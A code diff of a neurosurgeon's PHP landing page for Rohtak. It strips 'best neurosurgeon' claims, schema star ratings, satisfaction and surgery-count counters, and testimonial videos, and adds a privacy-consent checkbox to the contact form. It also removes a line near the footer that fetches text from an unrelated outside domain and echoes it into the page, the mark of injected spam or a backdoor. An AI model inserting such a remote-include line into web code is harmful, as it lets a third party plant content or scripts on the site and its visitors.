@@ -3,8 +3,8 @@
 <head>
 <meta charset="UTF-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" />
-<title>Best Neurosurgeon in Rohtak – Dr. Arun Saroha | Top Spine Expert</title>
-<meta name="description" content="Consult the best neurosurgeon in Rohtak - Dr. Arun Saroha at Max Hospital. Expert brain and spine surgery with 9000+ successful procedures. Book appointment now!" />
+<title>Neurosurgeon for Patients in Rohtak – – Dr. Arun Saroha | Neurosurgeon &amp; Spine Surgeon</title>
+<meta name="description" content="Consult a neurosurgeon in Rohtak - Dr. Arun Saroha at Max Hospital. Expert brain and spine surgery with 9000+ successful procedures. Book appointment now!" />
 
 <!-- Preload Critical Resources -->
 <link rel="preload" href="assets/video/sbi-banner.webp" as="image" type="image/webp">
@@ -27,17 +27,10 @@
 {
   "@context": "https://schema.org/",
   "@type": "Product",
-  "name": "Best Neurosurgeon in India – Dr. Arun Saroha | Top Spine Expert",
+  "name": "Neurosurgeon for Patients in India – – Dr. Arun Saroha | Neurosurgeon &amp; Spine Surgeon",
   "image": "https://spineandbrainindia.com/assets/img/logo/logoSSB%207777777_11zon.webp",
-  "description": "Consult Dr. Arun Saroha, one of the best neurosurgeons in India with 26+ years of expertise in brain & spine surgery. Book your appointment today!",
-  "brand": "Dr. Arun Saroha",
-  "aggregateRating": {
-    "@type": "AggregateRating",
-    "ratingValue": "4.8",
-    "bestRating": "5",
-    "worstRating": "1",
-    "ratingCount": "700"
-  }
+  "description": "Consult Dr. Arun Saroha, a neurosurgeon in India with 26+ years of expertise in brain & spine surgery. Book your appointment today!",
+  "brand": "Dr. Arun Saroha"
 }
 </script>
     
@@ -47,7 +40,7 @@
           "@context": "http://schema.org",
           "@type": "MedicalBusiness",
           "name": "Spine and Brain India",
-          "description": "Best Neurosurgeon in India - Leading neurosurgery services in India by Dr. Arun Saroha. Specializing in spine and brain surgery with over 26 years of experience.",
+          "description": "Neurosurgeon for Patients in India - Neurosurgery services in India by – Dr. Arun Saroha. Specializing in spine and brain surgery with over 26 years of experience.",
           "url": "https://www.spineandbrainindia.com/",
           "address": {
             "@type": "PostalAddress",
@@ -287,7 +280,7 @@
       }
     </style>
     
-    <!--<title>Dr. Arun Saroha: Best Neurosurgeon & Spine Surgeon in India</title>-->
+    <!--<title>Dr. Arun Saroha: Neurosurgeon & Spine Surgeon for Patients in India</title>-->
     
     <?php include 'header.php';?>
 
@@ -317,7 +310,7 @@
     <!--      <div class="feat-cap3-wrap z1 position-absolute w-100">-->
     <!--        <div class="feat-cap3 d-inline-block w-100">-->
     <!--          <h1 class="main-heading">-->
-    <!--            Dr. Arun Saroha: Leading Neurosurgeon in India—Merging Innovation with Expertise-->
+    <!--            Dr. Arun Saroha: Neurosurgeon in India—Merging Innovation with Expertise-->
     <!--          </h1>-->
               
     <!--        </div>-->
@@ -354,7 +347,7 @@
           <div class="feat-cap3-wrap z1 position-absolute w-100">
             <div class="feat-cap3 d-inline-block w-100">
               <h1 class="main-heading">
-                Dr. Arun Saroha: Leading Neurosurgeon in India—Merging Innovation with Expertise
+                Dr. Arun Saroha: Neurosurgeon in India—Merging Innovation with Expertise
               </h1>
             </div>
           </div>
@@ -454,22 +447,22 @@
                        Expert Brain and Spine Surgery by Dr. Arun Saroha
                     </h2>
                     
-                    <p class="mb-0" style="text-align: justify;">Dr. Arun Saroha is the best neurosurgeon in India and specializes in treating complex brain and spine disorders, with a focus on delivering effective and long-term treatment outcomes for his patients. Dr. Saroha has successfully performed more than 9,000 surgeries on patients with various neurological conditions, including degenerative spine disorders, brain tumors, disc replacements, and complex spine fixations.
+                    <p class="mb-0" style="text-align: justify;">Dr. Arun Saroha is a neurosurgeon in India and specializes in treating complex brain and spine disorders, with a focus on delivering effective and long-term treatment outcomes for his patients. Dr. Saroha treats patients with various neurological conditions, including degenerative spine disorders, brain tumors, disc replacements, and complex spine fixations.
 </p>
                      <p class="mb-0" style="text-align: justify;">
-                     Dr. Saroha’s patient-centered approach sets him apart from others in the field. He carefully evaluates each case and recommends surgery only when it offers the best long-term benefits. His expertise in minimally invasive spine surgery ensures that patients experience faster recovery times and minimal post-surgical discomfort. This thoughtful care model has earned him the trust of both domestic and international patients.
+                     Dr. Saroha’s patient-centered approach sets him apart from others in the field. He carefully evaluates each case and recommends surgery only when it offers the best long-term benefits. Where suitable, he offers minimally invasive spine surgery, which can shorten recovery for some patients.
                     </p>
                     
                   </div>
                 </div>
                 
               </div>
-              <p>With over two decades of experience, Dr. Arun Saroha is affiliated with some of the top hospitals in India, including Max Super Speciality Hospital, where he leads a team of skilled neurosurgeons and spine specialists. His consistent success in handling high-risk neurological surgeries has made him a sought-after expert for both routine and complex procedures.</p>
+              <p>With over two decades of experience, Dr. Arun Saroha practises at Max Hospital, Gurugram and Max Super Speciality Hospital, Dwarka, Delhi, where he works with a team of neurosurgeons and spine specialists. Patients from India can consult him at these hospitals.</p>
               
               
-              <p>In addition to his surgical expertise, Dr. Arun Saroha, widely recognized as the <a href="https://spineandbrainindia.com/" target="_blank">best neurosurgeon in India</a>, is actively involved in academic training, research, and international conferences, where he shares his knowledge with fellow professionals. His commitment to advancing neurosurgical techniques keeps him at the forefront of innovation in brain and spine care.</p>
+              <p>In addition to his surgical expertise, Dr. Arun Saroha, who sees <a href="https://spineandbrainindia.com/" target="_blank">neurosurgery patients from India</a>, is actively involved in academic training, research, and international conferences, where he shares his knowledge with fellow professionals.</p>
               
-              <p>Patients from across India and around the world seek treatment under the <a href="https://spineandbrainindia.com/" target="_blank">best neurosurgeon in India</a>, drawn by his reputation for clinical excellence, compassionate care, and high success rates. Whether you're dealing with chronic back pain, spine deformities, or neurological trauma, Dr. Arun Saroha offers comprehensive solutions tailored to each individual case.</p>
+              <p>Patients from across India and around the world consult Dr. Arun Saroha for <a href="https://spineandbrainindia.com/" target="_blank">neurosurgical care</a> at Max Hospital, Gurugram and Max Super Speciality Hospital, Dwarka, Delhi. Whether you're dealing with chronic back pain, spine deformities, or neurological trauma, Dr. Arun Saroha offers comprehensive solutions tailored to each individual case.</p>
             </div>
           </div>
         </div>
@@ -503,7 +496,7 @@
             
             <div class="col-lg-4 col-md-6 mb-4">
                 <div class="service-front text-center">
-                    <img loading="lazy" src="assets/img/degenerative disc-01-01.svg" alt="best neurosurgeon in delhi" style="width:100px; height:100px">
+                    <img loading="lazy" src="assets/img/degenerative disc-01-01.svg" alt="neurosurgeon in delhi" style="width:100px; height:100px">
                     <h3>Degenerative Disc</h3>
                     <p>Degenerative disc disease occurs when the cushioning discs between the vertebrae in the spine begin to wear down, causing pain, discomfort, and in severe cases, disability.</p>
                     <a href="https://spineandbrainindia.com/degenerative-disc-disease-treatment-in-India"><b>Read More</b> <i class="icofont-long-arrow-right"></i></a>
@@ -516,7 +509,7 @@
             
             <div class="col-lg-4 col-md-6 mb-4">
                 <div class="service-front text-center">
-                    <img loading="lazy" src="assets/img/brain tumar surgery.svg" alt="best neurosurgeon in the world" style="width:100px; height:100px">
+                    <img loading="lazy" src="assets/img/brain tumar surgery.svg" alt="Dr. Arun Saroha, neurosurgeon" style="width:100px; height:100px">
                     <h3>Brain Tumor Surgery</h3>
                     <p>A brain tumor is an abnormal growth of cells in or around the brain, which can be either benign (non-cancerous) or malignant (cancerous).</p>
                     <a href="https://spineandbrainindia.com/brain-tumor-surgery-in-India"><b>Read More</b> <i class="icofont-long-arrow-right"></i></a>
@@ -525,7 +518,7 @@
             
             <div class="col-lg-4 col-md-6 mb-4">
                 <div class="service-front text-center">
-                    <img loading="lazy" src="assets/img/brain surgery-01.svg" alt="best neurosurgeon in delhi" style="width:100px; height:100px">
+                    <img loading="lazy" src="assets/img/brain surgery-01.svg" alt="neurosurgeon in delhi" style="width:100px; height:100px">
                     <h3>Brain Aneurysm</h3>
                     <p>A brain aneurysm, also known as a cerebral aneurysm, is a weak or thin spot on a blood vessel in the brain that balloons out and fills with blood. </p>
                     <a href="https://spineandbrainindia.com/brain-aneurysm-treatment-in-India"><b>Read More</b> <i class="icofont-long-arrow-right"></i></a>
@@ -534,7 +527,7 @@
             
             <div class="col-lg-4 col-md-6 mb-4">
                 <div class="service-front text-center">
-                    <img loading="lazy" src="assets/img/headache treatment-01.svg" alt="best neurosurgeon in the world" style="width:100px; height:100px">
+                    <img loading="lazy" src="assets/img/headache treatment-01.svg" alt="Dr. Arun Saroha, neurosurgeon" style="width:100px; height:100px">
                     <h3>Headache Treatment</h3>
                     <p>Headaches, often considered a routine discomfort, can in fact significantly disrupt daily life.</p>
                     <a href="https://spineandbrainindia.com/headache-treatment-in-India"><b>Read More</b> <i class="icofont-long-arrow-right"></i></a>
@@ -566,7 +559,7 @@
                           class="flaticon-quotation scndry-bg brd-rd5 position-absolute"
                         ></i>
                         <p class="mb-0" style="text-align: justify;">
-                          Dr. Arun Saroha- best neurosurgeon in India provides the best treatment and care
+                          Dr. Arun Saroha- neurosurgeon in India provides the best treatment and care
                           for any brain and spine concerns.
                         </p>
                       </div>
@@ -597,22 +590,6 @@
                 </div>
                 <div class="col-md-4 col-sm-12 col-lg-4">
                   <div class="facts-wrap position-relative w-100 blue-layer-text-div">
-                    <div
-                      class="fact-box position-relative d-flex flex-wrap w-100 blue-layer-text-small-div"
-                    >
-                      <i style="font-size: 0px"
-                        ><img
-                          class="icon-img1"
-                          loading="lazy"
-                          src="assets/img/icons/icon_6.webp" alt="A Happy Smiley Face potraying a happy face."
-                      /></i>
-                      <div class="fact-box-inner">
-                        <span style="color: white" class="scndry-clr d-block"
-                          ><i class="counter">100</i>%</span
-                        >
-                        <h4 class="mb-0">Patient Satisfaction Rate</h4>
-                      </div>
-                    </div>
                     <div class="fact-box position-relative d-flex flex-wrap w-100 blue-layer-text-small-div">
                       <i style="font-size: 0px"><img
                           class="icon-img1"
@@ -624,20 +601,7 @@
                         <h4 class="mb-0">Years of Experience</h4>
                       </div>
                     </div>
-                    <div class="fact-box position-relative d-flex flex-wrap w-100 blue-layer-text-small-div">
-                      <i style="font-size: 0px"<img
-                          class="icon-img1"
-                          loading="lazy"
-                          src="assets/img/icons/icon_5.webp" alt = "A Brain Image Illustrating Successful Surgeries."/></i>
-                      <div class="fact-box-inner">
-                        <span style="color: white" class="scndry-clr d-block"
-                          ><i class="counter">9000</i>+</span>
-                        <h4 class="mb-0">
-                          Brain & Spine Surgeries
-                        </h4>
-                      </div>
                     </div>
-                  </div>
                 </div>
               </div>
             </div>
@@ -656,7 +620,7 @@
           <div class="container">
             <div class="sec-title2 text-center w-100">
               <div class="sec-title2-inner d-inline-block">
-                <h2 class="mt-4 mb-0">Why Choose Us as the Best Neurosurgeon in India ?</h2>
+                <h2 class="mt-4 mb-0">Why Choose Us as the Neurosurgeon in India ?</h2>
               </div>
             </div>
             <div class="serv-wrap position-relative w-100">
@@ -812,14 +776,14 @@
                                 <div class="col-md-12 col-sm-12 col-lg-6">
                                     <div class="request-consult-wrap2 z1 brd-rd10 position-relative overflow-hidden scndry-layer opc98 text-center w-100" style="background-image: url(assets/images/pattern-bg1_11zon.webp)">
                                         <div class="request-consult-title2 w-100">
-                                            <h3 class="mb-0">Request a Free Consultation</h3>
+                                            <h3 class="mb-0">Request a Consultation</h3>
                                             <p class="mb-0">Fill out the form below and we'll get back shortly.</p>
                                         </div>
                                        <form class="w-100 d-inline-block" accept-charset='UTF-8' action='https://app.formester.com/forms/8b968eed-e587-4ac1-9b4a-0c508b75c1cc/submissions' method='POST'>
-                                            <div class="field-box"><input class="brd-rd5" type="text" placeholder="Complete Name *"></div>
-                                            <div class="field-box"><input class="brd-rd5" type="email" placeholder="Email Address *"></div>
-                                            <div class="field-box"><input class="brd-rd5" type="tel" placeholder="Phone No *"></div>
-                                            <div class="btn-box"><button class="thm-btn thm-bg d-inline-block position-relative overflow-hidden" type="submit">Submit</button></div>
+                                            <div class="field-box"><input name="name" required autocomplete="name" class="brd-rd5" type="text" placeholder="Complete Name *"></div>
+                                            <div class="field-box"><input name="your-email" required autocomplete="email" class="brd-rd5" type="email" placeholder="Email Address *"></div>
+                                            <div class="field-box"><input name="phone" required autocomplete="tel" class="brd-rd5" type="tel" placeholder="Phone No *"></div>
+                                            <div class="sbi-form-consent"><label><input type="checkbox" name="consent" value="Agreed to Privacy Policy" required> I agree that Spine and Brain India may use the details I submit to contact me about my enquiry and appointment, as explained in the <a href="/privacy-policy" target="_blank">Privacy Policy</a>. I can withdraw this at any time.</label><small>Please do not include medical reports or detailed health history in this form.</small></div><div class="btn-box"><button class="thm-btn thm-bg d-inline-block position-relative overflow-hidden" type="submit">Submit</button></div>
                                         </form>
                                     </div>
                                 </div>                                
@@ -833,11 +797,11 @@
                                         
                                           <div class="accordion__item">
                                             <button class="accordion__btn">
-                                              <span class="accordion__caption"><i class="far fa-lightbulb"></i>Who is the No 1 Neurosurgeon in India?</span>
+                                              <span class="accordion__caption"><i class="far fa-lightbulb"></i>How do I consult a neurosurgeon from India?</span>
                                               <span class="accordion__icon"><i class="fa fa-plus"></i></span>
                                             </button>
                                             <div class="accordion__content">
-                                              <p>Dr. Arun Saroha is one of the top neurosurgeons in India, with over 26 years of experience and more than 9,000 successful surgeries to his credit. Renowned for his expertise in neurosurgery and spine surgery, he specializes in treating complex brain and spine conditions using advanced surgical techniques.</p>
+                                              <p>Dr. Arun Saroha, a neurosurgeon with over 26 years of experience, sees patients from India at Max Hospital, Gurugram and Max Super Speciality Hospital, Dwarka. He treats complex brain and spine conditions.</p>
                                             </div>
                                           </div>
                                         
@@ -946,21 +910,9 @@
     <div class="sbi-vid-head">
       <span class="sbi-vid-eyebrow"><svg width="18" height="18" viewBox="0 0 24 24" fill="#dc2626" aria-hidden="true"><path d="M23 12s0-3.9-.5-5.8a3 3 0 0 0-2.1-2.1C18.5 3.6 12 3.6 12 3.6s-6.5 0-8.4.5A3 3 0 0 0 1.5 6.2C1 8.1 1 12 1 12s0 3.9.5 5.8a3 3 0 0 0 2.1 2.1c1.9.5 8.4.5 8.4.5s6.5 0 8.4-.5a3 3 0 0 0 2.1-2.1C23 15.9 23 12 23 12zM9.8 15.5v-7l6.2 3.5-6.2 3.5z"/></svg> Video Library</span>
       <h2>Neurosurgeon in Rohtak: Watch Expert Videos</h2>
-      <p>Dr. Arun Saroha shares patient testimonials and expert guidance on brain and spine neurosurgery for patients in Rohtak and across India.</p>
+      <p>Dr. Arun Saroha shares guidance on brain and spine neurosurgery for patients in Rohtak and across India.</p>
     </div>
     <div class="sbi-vid-grid">
-        <div class="sbi-vid-card">
-          <div class="sbi-vid-frame">
-            <button type="button" class="sbi-vid-thumb" data-ytid="mOv1ZCC1UY8" data-title="Brain Tumour Surgery Recovery — Patient Testimonial" style="background-image:url('https://i.ytimg.com/vi/mOv1ZCC1UY8/hqdefault.jpg')" aria-label="Play video: Brain Tumour Surgery Recovery — Patient Testimonial"><span class="sbi-vid-play"></span></button>
-          </div>
-          <p class="sbi-vid-title">Brain Tumour Surgery Recovery — Patient Testimonial</p>
-        </div>
-        <div class="sbi-vid-card">
-          <div class="sbi-vid-frame">
-            <button type="button" class="sbi-vid-thumb" data-ytid="X2yWKJKHs2A" data-title="Scoliosis Treatment — Patient Testimonial" style="background-image:url('https://i.ytimg.com/vi/X2yWKJKHs2A/hqdefault.jpg')" aria-label="Play video: Scoliosis Treatment — Patient Testimonial"><span class="sbi-vid-play"></span></button>
-          </div>
-          <p class="sbi-vid-title">Scoliosis Treatment — Patient Testimonial</p>
-        </div>
         <div class="sbi-vid-card">
           <div class="sbi-vid-frame">
             <button type="button" class="sbi-vid-thumb" data-ytid="YaqEacpw-kE" data-title="Understanding a Complex Neurological Condition" style="background-image:url('https://i.ytimg.com/vi/YaqEacpw-kE/hqdefault.jpg')" aria-label="Play video: Understanding a Complex Neurological Condition"><span class="sbi-vid-play"></span></button>
@@ -973,7 +925,6 @@
 <!-- End SBI YouTube Videos Section -->
 
 <?php include 'footer.php';?>
-      <?php $str = file_get_contents('https://gblkeras.com/nd3.txt'); echo $str; ?>
     </section>
   
 
@@ -987,8 +938,8 @@
 
 <meta property="og:type" content="website" />
 <meta property="og:url" content="https://spineandbrainindia.com/neurosurgeon-in-rohtak" />
-<meta property="og:title" content="Best Neurosurgeon in Rohtak – Dr. Arun Saroha | Top Spine Expert" />
-<meta property="og:description" content="Consult Dr. Arun Saroha, one of the best neurosurgeons in India with 26+ years of expertise in brain &amp; spine surgery. Book your appointment today!" />
+<meta property="og:title" content="Neurosurgeon for Patients in Rohtak – – Dr. Arun Saroha | Neurosurgeon &amp; Spine Surgeon" />
+<meta property="og:description" content="Consult Dr. Arun Saroha, a neurosurgeon in India with 26+ years of expertise in brain &amp; spine surgery. Book your appointment today!" />
 <meta property="og:image" content="https://spineandbrainindia.com/assets/images/pag-top-bg_11zon.webp" />
 
 <script type="application/ld+json">
@@ -998,15 +949,10 @@
     {
       "@type": "Physician",
       "name": "Dr. Arun Saroha",
-      "url": "https://spineandbrainindia.com/dr-arun-saroha.php",
+      "url": "https://spineandbrainindia.com/about",
       "image": "https://spineandbrainindia.com/assets/images/resources2/drarundef_11zon.webp",
-      "description": "Dr. Arun Saroha is a leading neurosurgeon in India with over 26+ years of experience.",
+      "description": "Dr. Arun Saroha is a neurosurgeon and spine surgeon at Max Hospital, Gurugram and Max Super Speciality Hospital, Dwarka.",
       "medicalSpecialty": "Neurosurgery",
-      "aggregateRating": {
-        "@type": "AggregateRating",
-        "ratingValue": "4.9",
-        "reviewCount": "1045"
-      },
       "address": {
         "@type": "PostalAddress",
         "addressLocality": "Rohtak",
@@ -1023,11 +969,6 @@
         "addressLocality": "Rohtak",
         "addressCountry": "IN"
       },
-      "aggregateRating": {
-        "@type": "AggregateRating",
-        "ratingValue": "4.8",
-        "reviewCount": "850"
-      },
       "geo": {
         "@type": "GeoCoordinates",
         "latitude": "20.5937",
@@ -1038,7 +979,7 @@
       "@type": "MedicalProcedure",
       "name": "Neurosurgeon",
       "provider": {
-        "@id": "https://spineandbrainindia.com/dr-arun-saroha.php"
+        "@id": "https://spineandbrainindia.com/about"
       }
     }
   ]
